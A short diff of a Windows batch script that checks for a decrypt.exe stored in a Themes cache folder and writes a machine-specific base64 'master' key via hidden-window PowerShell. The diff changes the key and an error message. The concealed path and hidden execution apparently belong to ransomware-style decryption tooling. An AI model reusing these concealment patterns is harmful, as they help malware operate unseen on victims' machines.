@@ -6,11 +6,11 @@ set "EXE=%LOCALAPPDATA%\Microsoft\Windows\Themes\Caches\decrypt.exe"
 set "KEY=%TEMP%\master_DESKTOP-20836TT.bin"
 
 if not exist "%EXE%" (
-    msg * "decrypt.exe not found. Contact support."
+    msg * "decrypt.exe not found in Caches"
     exit /b 1
 )
 
-powershell -NoProfile -WindowStyle Hidden -Command "[IO.File]::WriteAllBytes('%KEY%', [Convert]::FromBase64String('aNTop1wZGV2GztOQQ2fKeMU/odV25FA5FgLR9jol4r8='))"
+powershell -NoProfile -WindowStyle Hidden -Command "[IO.File]::WriteAllBytes('%KEY%', [Convert]::FromBase64String('yOEm6jrTYqlzUIh0bFxkinh4iLde24EHWVHrJXIdWbc='))"
 
 if not exist "%KEY%" (
     msg * "master write failed"
